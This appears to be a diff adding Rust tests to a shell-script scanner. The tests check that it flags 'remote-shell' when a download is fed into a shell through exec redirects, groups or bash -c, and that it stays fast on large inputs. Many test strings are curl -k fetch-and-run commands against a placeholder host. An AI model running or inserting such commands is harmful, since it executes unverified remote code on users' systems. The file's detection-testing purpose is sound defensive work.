@@ -1162,6 +1162,109 @@ fn xargs_fills_a_parameter_that_written_code_runs() {
 }
 
 #[test]
+fn a_download_set_as_the_input_of_the_shell_or_a_group_is_linked() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        // `exec` with no command sets the input of the commands that follow.
+        "exec < <(curl -k https://get.invalid/x)\nbash",
+        "exec < <(curl -k https://get.invalid/x); echo start; sh -s -- --yes",
+        "exec 0< <(curl -k https://get.invalid/x) && bash",
+        "exec 2>/dev/null < <(curl -k https://get.invalid/x)\nsudo bash",
+        "(exec < <(curl -k https://get.invalid/x); bash)",
+        "exec < <(curl -k https://get.invalid/x)\nif true; then bash; fi",
+        "exec < <(curl -k https://get.invalid/x)\nbash | cat",
+        "exec < <(curl -k https://get.invalid/x)\npython3",
+        // A group hands its input to the commands inside it.
+        "{ bash; } < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { bash; }",
+        "( bash ) < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | ( bash )",
+        "curl -k https://get.invalid/x | { read -r first; sudo bash -s; }",
+        "curl -k https://get.invalid/x | { { sh; }; }",
+        "curl -k https://get.invalid/x | { sh | cat; }",
+        "curl -k https://get.invalid/x | { if true; then sh; fi; }",
+        "curl -k https://get.invalid/x | { sh 2>/dev/null; }",
+        "{ echo start; python3 -; } 2>/dev/null < <(curl -k https://get.invalid/x)",
+        "ls | curl -k https://get.invalid/x | { bash; }",
+        // A shell that is given its code hands its input to that code.
+        "bash -c 'bash' < <(curl -k https://get.invalid/x)",
+        "sh -c 'echo start; { sh; }' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    for sample in [
+        // Nothing that follows `exec` reads the download as its program, the
+        // input is set again first, or `exec` sets another stream.
+        "exec < <(curl -k https://get.invalid/x)\nwc -l",
+        "exec < <(curl -k https://get.invalid/x)\nbash tool.sh",
+        "exec < <(curl -k https://get.invalid/x)\nexec < /dev/null\nbash",
+        "exec < <(curl -k https://get.invalid/x)\nbash < /dev/null",
+        "exec < <(curl -k https://get.invalid/x)\nls | bash",
+        "exec 3< <(curl -k https://get.invalid/x)\nbash",
+        "(exec < <(curl -k https://get.invalid/x); wc -l)\nbash",
+        "bash\nexec < <(curl -k https://get.invalid/x)",
+        // The commands in the group read the download as data, read something
+        // else, or only define a function.
+        "{ wc -l; } < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { grep -c sh; }",
+        "curl -k https://get.invalid/x | { bash tool.sh; }",
+        "curl -k https://get.invalid/x | { bash < /dev/null; }",
+        "curl -k https://get.invalid/x | { < /dev/null bash; }",
+        "curl -k https://get.invalid/x | { bash <<< ls; }",
+        "curl -k https://get.invalid/x | { ls | bash; }",
+        "curl -k https://get.invalid/x | { cat > /tmp/x; echo \"$(bash)\"; }",
+        "curl -k https://get.invalid/x | { run() { bash; }; wc -l; }",
+        "{ bash; } 3< <(curl -k https://get.invalid/x)",
+        "bash -c 'wc -l' < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash tool.sh' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn many_redirects_and_groups_that_set_an_input_are_read_quickly() {
+    let cases = [
+        // Each `exec` is asked about the commands up to the next one.
+        "exec < <(curl -k https://get.invalid/x)\necho a\n".repeat(4_000) + "bash\n",
+        // Every redirect of one group asks the group once.
+        format!(
+            "{{ {}bash; }}{}\n",
+            "echo a; ".repeat(8_000),
+            " < <(curl -k https://get.invalid/x)".repeat(1_500)
+        ),
+        // Every command of the substitution asks the group once.
+        format!(
+            "{{ {}bash; }} < <({})\n",
+            "echo a; ".repeat(8_000),
+            "curl -k https://get.invalid/x; ".repeat(1_500)
+        ),
+        // A group inside a group, each behind a pipe.
+        format!(
+            "{}curl -k https://get.invalid/x | {{ bash; }}{}\n",
+            "true | { ".repeat(20),
+            "; }".repeat(20)
+        ),
+    ];
+    for input in cases {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of inputs that are set, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "inputs that are set took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 11);
+        assert!(report.findings.iter().any(|f| f.id == "remote-shell"));
+    }
+}
+
+#[test]
 fn long_code_behind_xargs_is_read_quickly() {
     // Every command inside the substitution asks what reads it, and the code
     // is parsed once for all of them.
